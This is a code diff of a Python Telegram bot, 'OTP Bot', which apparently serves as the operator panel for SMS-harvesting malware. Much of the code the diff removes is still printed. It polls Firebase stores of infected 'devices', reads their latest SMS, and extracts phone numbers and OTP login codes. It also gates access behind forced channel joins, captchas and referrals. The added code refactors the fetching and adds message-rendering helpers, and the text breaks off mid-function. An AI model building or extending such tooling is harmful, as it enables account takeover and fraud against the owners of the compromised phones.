-    patterns = [
-        r'\b(?:OTP|code|verification|verify|login|passcode)\D{0,20}(\d{4,8})\b',
-        r'\b(\d{4,8})\b(?:\D{0,20})(?:OTP|code|verification|verify|login)\b',
-    ]
-    
-    for pattern in patterns:
-        match = re.search(pattern, text, re.IGNORECASE)
-        if match:
-            try:
-                candidate = match.group(1)
-                if candidate and candidate.isdigit() and 4 <= len(candidate) <= 8:
-                    return candidate
-            except:
-                pass
-    
-    return None
-
-
-def _otp_short_message(sender: str, body: str) -> str:
-    parts = [part for part in re.split(r"[-_\s]+", str(sender)) if part]
-    brand = "SMS"
-    for part in parts:
-        p = part.strip()
-        if len(p) >= 3 and p.upper() not in ("S", "VM", "MSG", "SMS"):
-            brand = p
-            break
-    return f"{brand.title()} login code received."
-
-
-def _extract_number(sender: str) -> str:
-    if not sender:
-        return ""
-    digits = re.sub(r'\D', '', sender)
-    if len(digits) >= 10:
-        return digits[-10:]
-    return ""
-
-
-def extract_phone_from_messages(msgs) -> Optional[str]:
-    try:
-        if not isinstance(msgs, dict):
-            return None
-        counts = Counter()
-        for m in _newest_messages(msgs, limit=15):
-            if not isinstance(m, dict):
-                continue
-            text = _extract_msg_body(m)
-            for pat in _PHONE_PATTERNS:
-                for num in pat.findall(text):
-                    d = re.sub(r'\D', '', num)
-                    if len(d) == 10 and d[0] in '6789':
-                        counts[d] += 1
-                    elif len(d) == 12 and d.startswith('91') and d[2] in '6789':
-                        counts[d[2:]] += 1
-        return counts.most_common(1)[0][0] if counts else None
-    except Exception:
-        return None
-
-
-# ============================================================
-# FIREBASE FETCH
-# ============================================================
-async def _try_fetch_clients(session, fb_url: str):
-    data, status, _ = await fb_get_json(session, build_fb_endpoint(fb_url, ""))
-    if status == "SUCCESS" and isinstance(data, dict):
-        clients = None
-        if isinstance(data.get("clients"), dict):
-            clients = data["clients"]
-        elif isinstance(data.get("devices"), dict):
-            clients = data["devices"]
-        messages = data.get("messages") if isinstance(data.get("messages"), dict) else {}
-        if isinstance(clients, dict) and clients:
-            return clients, messages
-    (cdata, cst, _), (ddata, dst, _) = await asyncio.gather(
-        fb_get_json(session, build_fb_endpoint(fb_url, "clients"),
-                    max_bytes=FB_CLIENTS_MAX_BYTES, retries=0),
-        fb_get_json(session, build_fb_endpoint(fb_url, "devices"),
-                    max_bytes=FB_CLIENTS_MAX_BYTES, retries=0),
-    )
-    if cst == "SUCCESS" and isinstance(cdata, dict) and cdata:
-        return cdata, {}
-    if dst == "SUCCESS" and isinstance(ddata, dict) and ddata:
-        return ddata, {}
-    return {}, {}
-
-
-async def _fetch_phone_lookup(session, fb_url: str, cid: str):
-    try:
-        murl = build_fb_endpoint(fb_url, f"messages/{cid}",
-                                 query='orderBy="$key"&limitToLast=15')
-        fetched, status, _ = await fb_get_json(
-            session, murl, max_bytes=FB_CLIENTS_MAX_BYTES,
-            timeout=min(FB_REQUEST_TIMEOUT, 4), retries=0)
-        if status == "SUCCESS" and isinstance(fetched, dict):
-            return cid, extract_phone_from_messages(fetched)
-    except Exception:
-        pass
-    return cid, None
-
-
-async def fetch_devices_from_one(fb_url: str, fb_tag: str,
-                                 only_online: bool = True,
-                                 prefetched=None) -> Dict[str, dict]:
-    session = aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=FB_REQUEST_TIMEOUT))
-    result = {}
-    try:
-        clients, messages_node = prefetched or await _try_fetch_clients(session, fb_url)
-        if not clients:
-            return {}
-        phone_lookups = {}
-        lookup_ids = [
-            str(cid) for cid, info in clients.items()
-            if isinstance(info, dict)
-            and (not only_online or info.get("status") is True)
-            and not _get_mob_no(info)
-            and not isinstance(messages_node.get(cid), dict)
-        ][:50]
-        if lookup_ids:
-            lookup_results = await asyncio.gather(*[
-                _fetch_phone_lookup(session, fb_url, cid) for cid in lookup_ids
-            ], return_exceptions=True)
-            phone_lookups = {
-                cid: phone for result in lookup_results
-                if isinstance(result, tuple)
-                for cid, phone in [result]
-                if phone
-            }
-        for cid, info in clients.items():
-            try:
-                if not isinstance(info, dict):
-                    continue
-                is_online = info.get("status") is True
-                if only_online and not is_online:
-                    continue
-                if not only_online and is_online:
-                    continue
-                phone = _get_mob_no(info)
-                if not phone:
-                    m_data = messages_node.get(cid) if isinstance(messages_node, dict) else None
-                    if not isinstance(m_data, dict):
-                        try:
-                            ext = phone_lookups.get(str(cid))
-                            if ext:
-                                phone = ext
-                        except Exception:
-                            pass
-                    if isinstance(m_data, dict) and m_data:
-                        ext = extract_phone_from_messages(m_data)
-                        if ext:
-                            phone = ext
-                if not phone:
-                    continue
-                prefixed_id = f"{fb_tag}|{cid}"
-                result[prefixed_id] = {
-                    "name": _get_device_name(info, cid),
-                    "phone": phone,
-                    "raw": info,
-                    "online": is_online,
-                    "fb_url": fb_url,
-                    "fb_tag": fb_tag,
-                    "real_cid": cid,
-                }
-            except Exception:
-                continue
-        return result
-    finally:
-        try:
-            await session.close()
-        except Exception:
-            pass
-
-
-async def fetch_counts_from_one(fb_url: str, fb_tag: str, prefetched=None) -> Tuple[int, int]:
-    session = aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=FB_REQUEST_TIMEOUT))
-    online = 0
-    offline = 0
-    try:
-        clients, _ = prefetched or await _try_fetch_clients(session, fb_url)
-        if not clients:
-            return 0, 0
-        for cid, info in clients.items():
-            try:
-                if not isinstance(info, dict):
-                    continue
-                is_online = info.get("status") is True
-                if is_online:
-                    online += 1
-                else:
-                    offline += 1
-            except Exception:
-                continue
-        return online, offline
-    finally:
-        try:
-            await session.close()
-        except Exception:
-            pass
-
-
-async def fetch_counts_all_firebases(fb_list: List[tuple], prefetched=None) -> Tuple[int, int, Dict[str, dict]]:
-    prefetched = prefetched or {}
-    tasks = [fetch_counts_from_one(url, tag, prefetched=prefetched.get(url))
-             for url, tag in fb_list]
-    results = await asyncio.gather(*tasks, return_exceptions=True)
-    total_online = 0
-    total_offline = 0
-    per_fb: Dict[str, dict] = {}
-    for (url, tag), r in zip(fb_list, results):
-        if isinstance(r, Exception) or not r:
-            per_fb[tag] = {"online": 0, "offline": 0}
-            continue
-        per_fb[tag] = {"online": r[0], "offline": r[1]}
-        total_online += r[0]
-        total_offline += r[1]
-    return total_online, total_offline, per_fb
-
-
-async def fetch_devices_all_firebases(fb_list: List[tuple],
-                                       only_online: bool = True,
-                                       max_per_fb: int = 100,
-                                       prefetched=None) -> Dict[str, dict]:
-    prefetched = prefetched or {}
-    tasks = [fetch_devices_from_one(url, tag, only_online,
-                                     prefetched=prefetched.get(url))
-             for url, tag in fb_list]
-    results = await asyncio.gather(*tasks, return_exceptions=True)
-    merged = {}
-    for r in results:
-        if isinstance(r, Exception) or not r:
-            continue
-        for k, v in list(r.items())[:max_per_fb]:
-            merged[k] = v
-    return merged
-
-
 async def refresh_global_device_cache():
     global global_device_cache, _last_refresh_time
-    if not global_fb_list:
-        global_device_cache = {
-            "devices": {}, "online_count": 0, "offline_count": 0,
-            "per_fb": {},
-            "updated_at": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
-        }
-        _save_global_device_cache(global_device_cache)
-        _last_refresh_time = time.monotonic()
-        return global_device_cache
+    _sync_runtime_flags_from_db()
+    fb_entries = [{"url": url, "tag": tag} for url, tag in global_fb_list]
     try:
-        devices_task = fetch_devices_all_firebases(
-            global_fb_list, only_online=True, max_per_fb=150)
-        counts_task = fetch_counts_all_firebases(global_fb_list)
-        devices, (online_count, offline_count, per_fb) = await asyncio.gather(
-            devices_task, counts_task)
-        global_device_cache = {
-            "devices": devices or {},
-            "online_count": len(devices or {}),
-            "raw_online_count": online_count,
-            "offline_count": offline_count,
-            "per_fb": per_fb or {},
-            "updated_at": datetime.now().strftime("%Y-%m-%d %H:%M:%S"),
-        }
-        _save_global_device_cache(global_device_cache)
+        cache = await refresh_firebase_metadata(fb_entries)
+        global_device_cache = cache
+        _save_global_device_cache(cache)
         _last_refresh_time = time.monotonic()
     except Exception as exc:
         logger.error("global device cache refresh failed: %s", exc)
@@ -1037,11 +472,9 @@ async def refresh_global_device_cache():
 
 
 async def _global_device_refresh_loop():
-    global _last_refresh_time
     while True:
         try:
             await refresh_global_device_cache()
-            _last_refresh_time = time.monotonic()
             await asyncio.sleep(ADMIN_DEVICE_REFRESH_INTERVAL)
         except asyncio.CancelledError:
             raise
@@ -1050,442 +483,11 @@ async def _global_device_refresh_loop():
             await asyncio.sleep(ADMIN_DEVICE_REFRESH_INTERVAL)
 
 
-async def fetch_last_sms(fb_url: str, device_id: str, limit: int = FB_MESSAGES_LIMIT):
-    session = aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=FB_REQUEST_TIMEOUT))
-    try:
-        url = build_fb_endpoint(fb_url, f"messages/{device_id}",
-                                query=f'orderBy="$key"&limitToLast={limit}')
-        data, status, _ = await fb_get_json(session, url)
-        if status == "SUCCESS" and isinstance(data, (dict, list)):
-            return _newest_with_keys(data, limit=limit)
-        url = build_fb_endpoint(fb_url, f"messages/{device_id}")
-        data, status, _ = await fb_get_json(session, url)
-        if status != "SUCCESS" or not isinstance(data, (dict, list)):
-            return []
-        return _newest_with_keys(data, limit=limit)
-    finally:
-        try:
-            await session.close()
-        except Exception:
-            pass
-
-
 # ============================================================
-# SESSION STORE
+# HTML & CUSTOM EMOJI SAFE RENDERERS
 # ============================================================
-user_sessions: Dict[int, dict] = {}
-sms_monitor_tasks: Dict[int, asyncio.Task] = {}
-sms_monitor_state: Dict[int, dict] = {}
-admin_panel_live_tasks: Dict[int, asyncio.Task] = {}
-bot_instance: Optional[Bot] = None
-BOT_USERNAME: str = "Otp_random_bot"
-
-
-# ============================================================
-# FORCE JOIN HELPERS
-# ============================================================
-def _is_member_status(status: str) -> bool:
-    return status in {"member", "administrator", "creator"}
-
-
-async def get_unjoined_channels(bot, user_id: int) -> List[dict]:
-    unjoined = []
-    if user_id in ADMIN_IDS:
-        return unjoined
-    for channel in REQUIRED_CHANNELS:
-        try:
-            member = await bot.get_chat_member(chat_id=channel["id"], user_id=user_id)
-            if not _is_member_status(member.status):
-                unjoined.append(channel)
-        except Exception:
-            unjoined.append(channel)
-    return unjoined
-
-
-async def check_force_join(bot, user_id: int) -> bool:
-    if user_id in ADMIN_IDS:
-        return True
-    if not REQUIRED_CHANNELS:
-        return True
-    for channel in REQUIRED_CHANNELS:
-        try:
-            member = await bot.get_chat_member(chat_id=channel["id"], user_id=user_id)
-            if not _is_member_status(member.status):
-                return False
-        except Exception:
-            return False
-    return True
-
-
-async def _check_required_channels(bot, uid: int):
-    missing = []
-    for channel in REQUIRED_CHANNELS:
-        try:
-            member = await bot.get_chat_member(chat_id=channel["id"], user_id=uid)
-            if not _is_member_status(member.status):
-                missing.append(channel["label"])
-        except Exception as exc:
-            logger.warning("force join check failed for %s: %s", channel["id"], exc)
-            missing.append(channel["label"])
-    return not missing, missing
-
-
-def build_dynamic_force_join_keyboard(unjoined_channels: List[dict]) -> InlineKeyboardMarkup:
-    rows: List[List[InlineKeyboardButton]] = []
-    styles = ["danger", "primary", "danger", "primary"]
-    for i, c in enumerate(unjoined_channels):
-        style = styles[i % len(styles)]
-        try:
-            btn = InlineKeyboardButton(
-                text=f"𝗝𝗢𝗜𝗡 {c.get('label','CHANNEL')[:25]}",
-                url=c["url"],
-                api_kwargs={"style": style}
-            )
-        except TypeError:
-            btn = InlineKeyboardButton(
-                text=f"𝗝𝗢𝗜𝗡 {c.get('label','CHANNEL')[:25]}", url=c["url"])
-        rows.append([btn])
-    try:
-        check_btn = InlineKeyboardButton(
-            text="✅ 𝗖𝗛𝗘𝗖𝗞 𝗠𝗘𝗠𝗕𝗘𝗥𝗦𝗛𝗜𝗣",
-            callback_data="force_verify",
-            api_kwargs={"style": "success"})
-    except TypeError:
-        check_btn = InlineKeyboardButton(
-            text="✅ 𝗖𝗛𝗘𝗖𝗞 𝗠𝗘𝗠𝗕𝗘𝗥𝗦𝗛𝗜𝗣", callback_data="force_verify")
-    rows.append([check_btn])
-    return InlineKeyboardMarkup(rows)
-
-
-def _force_join_kb():
-    rows = []
-    for channel in REQUIRED_CHANNELS:
-        if channel.get("url"):
-            try:
-                rows.append([InlineKeyboardButton(
-                    f"🔗 𝗝𝗢𝗜𝗡 {channel['label']}",
-                    url=channel["url"],
-                    api_kwargs={"style": "primary"})])
-            except TypeError:
-                rows.append([InlineKeyboardButton(
-                    f"🔗 𝗝𝗢𝗜𝗡 {channel['label']}", url=channel["url"])])
-    rows.append([styled_button("✅ 𝗩𝗘𝗥𝗜𝗙𝗬 𝗝𝗢𝗜𝗡", "force_verify", "success")])
-    return InlineKeyboardMarkup(rows)
-
-
-def build_forcejoin_caption(first_name: str = "User") -> str:
-    return (
-        "🔗 𝗖𝗛𝗔𝗡𝗡𝗘𝗟 𝗝𝗢𝗜𝗡 𝗥𝗘𝗤𝗨𝗜𝗥𝗘𝗗\n\n"
-        f"👋 Hi {first_name}!\n\n"
-        "Join all channels below, then tap\n"
-        "✅ 𝗖𝗛𝗘𝗖𝗞 𝗠𝗘𝗠𝗕𝗘𝗥𝗦𝗛𝗜𝗣"
-    )
-
-
-def build_welcome_caption_joined(first_name: str, user_id: int) -> str:
-    safe_name = (first_name or "User").strip()
-    refer_link = f"https://t.me/{BOT_USERNAME}?start=ref_{user_id}"
-
-    if user_id in ADMIN_IDS:
-        remaining = "Unlimited ♾️"
-    else:
-        remaining = format_remaining_time(user_id)
-
-    rec = _ensure_user_record(user_id)
-    ref_count = rec.get("referral_count", 0)
-
-    return (
-        f"🌸 𝗛𝗶𝗶 {safe_name} ⚡\n\n"
-        "🚀 𝗪𝗲𝗹𝗰𝗼𝗺𝗲 𝘁𝗼 𝗢𝗧𝗣 𝗕𝗼𝘁 ✴️\n\n"
-        f"⏳ 𝗔𝗖𝗖𝗘𝗦𝗦 : {remaining}\n\n"
-        f"🔗 𝗬𝗢𝗨𝗥 𝗥𝗘𝗙𝗘𝗥𝗥𝗔𝗟 𝗟𝗜𝗡𝗞 :\n<code>{refer_link}</code>\n\n"
-        f"📊 𝗧𝗢𝗧𝗔𝗟 𝗥𝗘𝗙𝗘𝗥𝗥𝗔𝗟𝗦 : {ref_count}\n\n"
-        "🎁 𝟭 𝗥𝗘𝗙𝗘𝗥 = 𝟯 𝗛𝗢𝗨𝗥𝗦 𝗔𝗖𝗖𝗘𝗦𝗦\n\n"
-        "👇 𝗧𝗮𝗽 𝗯𝗲𝗹𝗼𝘄 𝘁𝗼 𝘀𝘁𝗮𝗿𝘁"
-    )
-
-
-# ============================================================
-# CAPTCHA
-# ============================================================
-def _new_math_captcha():
-    a = random.randint(2, 20)
-    b = random.randint(2, 20)
-    op = random.choice(("+", "-", "×"))
-    answer = a + b if op == "+" else a - b if op == "-" else a * b
-    return f"{a} {op} {b}", answer
-
-
-# ============================================================
-# SEND WELCOME
-# ============================================================
-async def send_welcome_photo(chat_id: int, first_name: str, *,
-                              user_id: int = 0,
-                              show_force_join: bool,
-                              reply_markup=None, bot=None):
-    try:
-        if show_force_join:
-            caption = build_forcejoin_caption(first_name)
-        else:
-            caption = build_welcome_caption_joined(first_name, user_id)
-        payload = {
-            "chat_id": chat_id,
-            "photo": WELCOME_IMAGE_URL,
-            "caption": _bold_blockquote(caption),
-            "parse_mode": "HTML",
-        }
-        if reply_markup is not None:
-            if hasattr(reply_markup, "to_dict"):
-                payload["reply_markup"] = reply_markup.to_dict()
-            else:
-                payload["reply_markup"] = reply_markup
-        url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendPhoto"
-        async with aiohttp.ClientSession() as session:
-            async with session.post(url, json=payload,
-                                     timeout=aiohttp.ClientTimeout(total=15)) as resp:
-                data = await resp.json()
-                if data.get("ok"):
-                    return
-                if bot:
-                    await bot.send_message(
-                        chat_id=chat_id, text=_bold_blockquote(caption),
-                        parse_mode="HTML", reply_markup=reply_markup)
-    except Exception as e:
-        logger.error(f"[WELCOME] error: {e}")
-
-
-# ============================================================
-# ACCESS MIDDLEWARE
-# ============================================================
-async def _require_access(update: Update, context: ContextTypes.DEFAULT_TYPE,
-                          *, edit_target=None):
-    _sync_runtime_flags_from_db()
-    user = update.effective_user
-    uid = user.id
-
-    # 1) Maintenance
-    if maintenance_mode and uid not in ADMIN_IDS:
-        maintenance_text = _bold_blockquote(
-            "🛠️ 𝗕𝗢𝗧 𝗠𝗔𝗜𝗡𝗧𝗘𝗡𝗔𝗡𝗖𝗘 𝗠𝗢𝗗𝗘 𝗢𝗡 ⚙️")
-        if edit_target is not None and update.callback_query:
-            try:
-                cq = update.callback_query
-                if getattr(cq.message, "photo", None):
-                    await cq.edit_message_caption(
-                        caption=maintenance_text, parse_mode="HTML")
-                else:
-                    await cq.edit_message_text(
-                        maintenance_text, parse_mode="HTML")
-            except Exception:
-                pass
-        elif update.effective_message:
-            try:
-                await update.effective_message.reply_text(
-                    maintenance_text, parse_mode="HTML")
-            except Exception:
-                pass
-        return False
-
-    # 2) Force Join
-    if REQUIRED_CHANNELS and uid not in ADMIN_IDS:
-        joined = await check_force_join(context.bot, uid)
-        user_access_state[uid] = joined
-        if not joined:
-            verified_access_users.discard(uid)
-            context.user_data.pop("force_join_captcha", None)
-            context.user_data.pop("force_join_verified", None)
-            unjoined = await get_unjoined_channels(context.bot, uid)
-            kb = build_dynamic_force_join_keyboard(unjoined)
-            caption = build_forcejoin_caption(user.first_name or "User")
-            if edit_target is not None and update.callback_query:
-                try:
-                    await update.callback_query.edit_message_caption(
-                        caption=_bold_blockquote(caption),
-                        parse_mode="HTML", reply_markup=kb)
-                    return False
-                except Exception:
-                    pass
-            chat_id = (update.effective_chat.id if update.effective_chat
-                       else update.callback_query.message.chat_id)
-            await send_welcome_photo(
-                chat_id=chat_id, first_name=user.first_name or "User",
-                user_id=uid, show_force_join=True,
-                reply_markup=kb, bot=context.bot)
-            return False
-
-        # 3) Captcha
-        if (captcha_enabled and uid not in ADMIN_IDS
-                and uid not in verified_access_users
-                and not context.user_data.get("force_join_verified")):
-            question, answer = _new_math_captcha()
-            context.user_data["force_join_captcha"] = answer
-            captcha_text = _bold_blockquote(
-                f"🔐 𝗩𝗘𝗥𝗜𝗙𝗬 𝗖𝗔𝗣𝗧𝗖𝗛𝗔\n\n"
-                f"🧮 Solve: {question} = ?")
-            if edit_target is not None and update.callback_query:
-                try:
-                    cq = update.callback_query
-                    if getattr(cq.message, "photo", None):
-                        await cq.edit_message_caption(
-                            caption=captcha_text, parse_mode="HTML")
-                    else:
-                        await cq.edit_message_text(
-                            captcha_text, parse_mode="HTML")
-                    return False
-                except Exception:
-                    pass
-            chat_id = (update.effective_chat.id if update.effective_chat
-                       else update.callback_query.message.chat_id)
-            await context.bot.send_message(
-                chat_id=chat_id, text=captcha_text, parse_mode="HTML")
-            return False
-
-    # 4) Access Time Check
-    if uid not in ADMIN_IDS and not has_access(uid):
-        access_msg = _bold_blockquote(
-            "⚠️ 𝗔𝗖𝗖𝗘𝗦𝗦 𝗥𝗘𝗦𝗧𝗥𝗜𝗖𝗧𝗘𝗗\n\n"
-            "🔒 𝗬𝗼𝘂𝗿 𝗮𝗰𝗰𝗲𝘀𝘀 𝗵𝗮𝘀 𝗲𝘅𝗽𝗶𝗿𝗲𝗱.\n\n"
-            "🎁 𝟭 𝗥𝗘𝗙𝗘𝗥 = 𝟯 𝗛𝗢𝗨𝗥𝗦 𝗔𝗖𝗖𝗘𝗦𝗦\n\n"
-            "🔗 𝗬𝗢𝗨𝗥 𝗥𝗘𝗙𝗘𝗥𝗥𝗔𝗟 𝗟𝗜𝗡𝗞 :\n"
-            f"<code>https://t.me/{BOT_USERNAME}?start=ref_{uid}</code>\n\n"
-            "📌 𝗦𝗵𝗮𝗿𝗲 𝘁𝗵𝗶𝘀 𝗹𝗶𝗻𝗸 𝘄𝗶𝘁𝗵 𝗳𝗿𝗶𝗲𝗻𝗱𝘀 𝘁𝗼 𝗴𝗲𝘁 𝗮𝗰𝗰𝗲𝘀𝘀!")
-        if edit_target is not None and update.callback_query:
-            try:
-                cq = update.callback_query
-                if getattr(cq.message, "photo", None):
-                    await cq.edit_message_caption(
-                        caption=access_msg, parse_mode="HTML")
-                else:
-                    await cq.edit_message_text(
-                        access_msg, parse_mode="HTML")
-                return False
-            except Exception:
-                pass
-        if update.effective_message:
-            try:
-                await update.effective_message.reply_text(
-                    access_msg, parse_mode="HTML")
-            except Exception:
-                pass
-        return False
-
-    return True
-
-
-# ============================================================
-# FORCE VERIFY CALLBACK
-# ============================================================
-async def force_verify_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    q = update.callback_query
-    await q.answer()
-    uid = q.from_user.id
-    first_name = q.from_user.first_name or "User"
-
-    if maintenance_mode and uid not in ADMIN_IDS:
-        try:
-            await q.edit_message_caption(
-                caption=_bold_blockquote("🛠️ 𝗠𝗔𝗜𝗡𝗧𝗘𝗡𝗔𝗡𝗖𝗘 𝗠𝗢𝗗𝗘 𝗢𝗡"),
-                parse_mode="HTML")
-        except Exception:
-            pass
-        return
-
-    joined = await check_force_join(context.bot, uid)
-    user_access_state[uid] = joined
-
-    if joined:
-        verified_access_users.discard(uid)
-        context.user_data.pop("force_join_captcha", None)
-        context.user_data.pop("force_join_verified", None)
-        try:
-            await q.answer("✅ All channels joined!")
-        except Exception:
-            pass
-        try:
-            await q.message.delete()
-        except Exception:
-            pass
-        if captcha_enabled and uid not in ADMIN_IDS:
-            question, answer = _new_math_captcha()
-            context.user_data["force_join_captcha"] = answer
-            await context.bot.send_message(
-                chat_id=q.message.chat_id,
-                text=_bold_blockquote(
-                    f"🔐 𝗩𝗘𝗥𝗜𝗙𝗬 𝗖𝗔𝗣𝗧𝗖𝗛𝗔\n\n"
-                    f"🧮 Solve: {question} = ?"),
-                parse_mode="HTML")
-        else:
-            await _send_main_menu(context, q.message.chat_id, first_name, uid)
-    else:
-        verified_access_users.discard(uid)
-        context.user_data.pop("force_join_captcha", None)
-        unjoined = await get_unjoined_channels(context.bot, uid)
-        try:
-            await q.answer("❌ Join all channels first!", show_alert=True)
-        except Exception:
-            pass
-        kb = build_dynamic_force_join_keyboard(unjoined)
-        try:
-            await q.message.delete()
-        except Exception:
-            pass
-        await send_welcome_photo(
-            chat_id=q.message.chat_id, first_name=first_name,
-            user_id=uid, show_force_join=True,
-            reply_markup=kb, bot=context.bot)
-
-
-# ============================================================
-# MAIN MENU
-# ============================================================
-def open_panel_button(label: str = "🚀 𝗢𝗣𝗘𝗡 𝗣𝗔𝗡𝗘𝗟") -> InlineKeyboardButton:
-    """Return Telegram Mini App launch button when HTTPS WEBAPP_URL is configured."""
-    current_url = get_settings().webapp_url or WEBAPP_URL
-    if current_url.startswith("https://"):
-        return InlineKeyboardButton(label, web_app=WebAppInfo(url=current_url))
-    return styled_button(label, "open_panel_unconfigured", "primary")
-
-
-def connect_inline_kb():
-    return InlineKeyboardMarkup([
-        [open_panel_button("🚀 𝗢𝗣𝗘𝗡 𝗣𝗔𝗡𝗘𝗟")],
-        [styled_button("🎲 𝗚𝗘𝗡𝗘𝗥𝗔𝗧𝗘 𝗡𝗨𝗠𝗕𝗘𝗥", "generate_number", "success")],
-    ])
-
-
-async def _send_main_menu(context, chat_id: int, first_name: str, uid: int):
-    kb = connect_inline_kb()
-    try:
-        await context.bot.send_photo(
-            chat_id=chat_id,
-            photo=WELCOME_IMAGE_URL,
-            caption=_bold_blockquote(build_welcome_caption_joined(first_name, uid)),
-            parse_mode="HTML",
-            reply_markup=kb,
-        )
-    except Exception as exc:
-        logger.warning("welcome image failed, text fallback: %s", exc)
-        await context.bot.send_message(
-            chat_id=chat_id,
-            text=_bold_blockquote(build_welcome_caption_joined(first_name, uid)),
-            parse_mode="HTML",
-            reply_markup=kb,
-        )
-
-
-# ============================================================
-# STYLING HELPERS
-# ============================================================
-def make_blockquote(text: str) -> str:
-    if not text:
-        return text
-    stripped = text.strip()
-    if stripped.startswith("<blockquote>") or stripped.startswith(">"):
-        return text
-    return f"<blockquote>{text}</blockquote>"
-
-
 def _bold_blockquote(text: str) -> str:
+    """Format message text inside an HTML blockquote while preserving <code> and <tg-emoji>."""
     if str(text).lstrip().startswith("<blockquote>"):
         return str(text)
     raw = str(text)
@@ -1507,14 +509,17 @@ def _bold_blockquote(text: str) -> str:
     pieces = []
     cursor = 0
     pattern = re.compile(
-        r"(?P<html_code><code>(?P<html_inner>.*?)</code>)|(?P<bt>`(?P<bt_inner>[^`]+)`)",
+        r"(?P<tg_emoji><tg-emoji\s+emoji-id=\"[^\"]+\">.*?</tg-emoji>)"
+        r"|(?P<html_code><code>(?P<html_inner>.*?)</code>)"
+        r"|(?P<bt>`(?P<bt_inner>[^`]+)`)",
         re.DOTALL | re.IGNORECASE,
     )
     for match in pattern.finditer(raw):
         pieces.append(convert_plain(raw[cursor:match.start()]))
-        if match.group("html_code"):
-            inner = match.group("html_inner")
-            pieces.append(f"<code>{html_escape(inner, quote=False)}</code>")
+        if match.group("tg_emoji"):
+            pieces.append(match.group("tg_emoji"))
+        elif match.group("html_code"):
+            pieces.append(f"<code>{html_escape(match.group('html_inner'), quote=False)}</code>")
         else:
             pieces.append(f"<code>{html_escape(match.group('bt_inner'), quote=False)}</code>")
         cursor = match.end()
@@ -1522,355 +527,652 @@ def _bold_blockquote(text: str) -> str:
     return f"<blockquote>{''.join(pieces)}</blockquote>"
 
 
-def styled_button(text: str, callback_data: str, style: str = None,
-                  icon_custom_emoji_id: str = None):
-    kwargs = {"callback_data": callback_data}
+def _strip_markup_custom_emojis(markup: Optional[InlineKeyboardMarkup]) -> Optional[InlineKeyboardMarkup]:
+    if markup is None:
+        return None
+    rows = []
+    for row in markup.inline_keyboard:
+        new_row = []
+        for btn in row:
+            new_row.append(
+                InlineKeyboardButton(
+                    text=btn.text,
+                    url=btn.url,
+                    callback_data=btn.callback_data,
+                    web_app=btn.web_app,
+                )
+            )
+        rows.append(new_row)
+    return InlineKeyboardMarkup(rows)
+
+
+async def _safe_send_html(bot: Bot, chat_id: int, html_text: str, reply_markup=None):
+    try:
+        return await bot.send_message(
+            chat_id=chat_id,
+            text=html_text,
+            parse_mode="HTML",
+            reply_markup=reply_markup,
+        )
+    except BadRequest:
+        return await bot.send_message(
+            chat_id=chat_id,
+            text=strip_tg_emoji_tags(html_text),
+            parse_mode="HTML",
+            reply_markup=_strip_markup_custom_emojis(reply_markup),
+        )
+
+
+async def _safe_edit_callback_message(q, text: str, *, parse_mode: str = "HTML", reply_markup=None):
+    msg = q.message
+    is_photo = bool(getattr(msg, "photo", None))
+    formatted = _bold_blockquote(text) if parse_mode == "HTML" else text
+    try:
+        if is_photo:
+            await q.edit_message_caption(caption=formatted, parse_mode=parse_mode, reply_markup=reply_markup)
+        else:
+            await q.edit_message_text(formatted, parse_mode=parse_mode, reply_markup=reply_markup)
+        return True
+    except BadRequest as exc:
+        if "message is not modified" in str(exc).lower():
+            return True
+        # Safe fallback stripping custom emoji tags/icons
+        fallback_text = strip_tg_emoji_tags(formatted)
+        fallback_markup = _strip_markup_custom_emojis(reply_markup)
+        try:
+            if is_photo:
+                await q.edit_message_caption(caption=fallback_text, parse_mode=parse_mode, reply_markup=fallback_markup)
+            else:
+                await q.edit_message_text(fallback_text, parse_mode=parse_mode, reply_markup=fallback_markup)
+            return True
+        except Exception:
+            pass
+    except Exception as exc:
+        if "message is not modified" in str(exc).lower():
+            return True
+
+    try:
+        await msg.delete()
+    except Exception:
+        pass
+    try:
+        await _safe_send_html(q.bot, msg.chat_id, strip_tg_emoji_tags(formatted), reply_markup=_strip_markup_custom_emojis(reply_markup))
+        return True
+    except Exception as exc2:
+        logger.error("safe edit fallback failed: %s", exc2)
+        return False
+
+
+async def _call_bot_api_json(bot: Bot, method: str, payload: dict) -> dict:
+    """Call Bot API HTTP JSON endpoint (used for Bot API 10.1-10.3 Rich Messages)."""
+    token = getattr(bot, "token", None) or BOT_TOKEN
+    if not token:
+        raise RuntimeError("Missing bot token for Bot API call")
+    base_url = str(getattr(bot, "base_url", "") or "").strip()
+    if base_url and token in base_url:
+        endpoint = f"{base_url.rstrip('/')}/{method}"
+    else:
+        endpoint = f"https://api.telegram.org/bot{token}/{method}"
+
+    timeout = aiohttp.ClientTimeout(total=10)
+    async with aiohttp.ClientSession(timeout=timeout) as session:
+        async with session.post(endpoint, json=payload) as resp:
+            data = await resp.json(content_type=None)
+            if resp.status != 200 or not isinstance(data, dict) or not data.get("ok"):
+                desc = data.get("description") if isinstance(data, dict) else f"HTTP {resp.status}"
+                raise RuntimeError(f"Telegram {method} failed ({resp.status}): {desc}")
+            return data
+
+
+async def _send_rich_html(
+    bot: Bot,
+    chat_id: int,
+    rich_html: str,
+    *,
+    reply_markup=None,
+    fallback_html: Optional[str] = None,
+    media: Optional[List[dict]] = None,
+    try_only: bool = False,
+):
+    """Send a Bot API 10.1+ InputRichMessage HTML card, falling back cleanly if unsupported."""
+    payload: dict = {
+        "chat_id": chat_id,
+        "rich_message": {"html": rich_html},
+    }
+    if media:
+        payload["rich_message"]["media"] = media
+    if reply_markup is not None:
+        payload["reply_markup"] = reply_markup.to_dict() if hasattr(reply_markup, "to_dict") else reply_markup
+
+    try:
+        return await _call_bot_api_json(bot, "sendRichMessage", payload)
+    except Exception as first_exc:
+        stripped_html = strip_tg_emoji_tags(rich_html)
+        stripped_markup = _strip_markup_custom_emojis(reply_markup)
+        if stripped_html != rich_html or stripped_markup is not reply_markup:
+            retry_payload: dict = {
+                "chat_id": chat_id,
+                "rich_message": {"html": stripped_html},
+            }
+            if media:
+                retry_payload["rich_message"]["media"] = media
+            if stripped_markup is not None:
+                retry_payload["reply_markup"] = (
+                    stripped_markup.to_dict() if hasattr(stripped_markup, "to_dict") else stripped_markup
+                )
+            try:
